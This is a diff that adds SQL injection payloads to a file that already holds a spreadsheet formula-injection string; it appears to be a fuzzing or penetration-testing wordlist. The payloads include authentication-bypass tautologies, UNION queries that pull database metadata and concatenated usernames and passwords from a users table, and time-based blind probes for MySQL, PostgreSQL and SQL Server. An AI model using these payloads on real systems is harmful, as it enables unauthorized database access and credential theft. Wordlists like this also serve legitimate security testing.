@@ -1,1 +1,31 @@
 =cmd|'calc'!A0
+
+' OR '1'='1
+1 OR 1=1
+admin' -- 
+' OR 1=1; -- 
+1' UNION SELECT null, user(), database(), version(); -- 
+1 AND SLEEP(5)
+' OR IF(1=1, SLEEP(5), 0) -- 
+1' UNION SELECT table_name FROM information_schema.tables -- 
+1' OR IF(1=1, SLEEP(5), 0) -- 
+'; SELECT IF(1=1, SLEEP(10), 0); -- 
+10' AND IF((SELECT LENGTH(user()) > 0), SLEEP(3), 0) -- 
+' AND '1'='1
+' OR '1'='2
+1' AND (SELECT CASE WHEN (1=1) THEN 'true' ELSE 'false' END)='true' -- 
+1' AND (SELECT 1/0 FROM DUAL) -- 
+' OR (SELECT COUNT(*) FROM non_existing_table) -- 
+' UNION SELECT NULL, user(), database(), version() -- 
+' UNION ALL SELECT 1,2,group_concat(column_name) FROM information_schema.columns WHERE table_name='users' -- 
+1' UNION SELECT 1, concat(username, ':', password) FROM users -- 
+1' UNION SELECT id, product_name, price FROM products WHERE price > 1000 -- 
+1' AND SLEEP(5) -- 
+' OR IF(1=1, SLEEP(5), 0) -- 
+' OR IF(LENGTH(user()) > 0, SLEEP(5), 0) -- 
+10' AND IF((SELECT COUNT(*) FROM users) > 1, SLEEP(3), 0) -- 
+' OR IF(ASCII(SUBSTRING(user(), 1, 1)) > 77, SLEEP(5), 0) -- 
+'; SELECT IF(1=1, SLEEP(5), 0); -- 
+1'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) END -- 
+'; WAITFOR DELAY '00:00:05' -- 
+
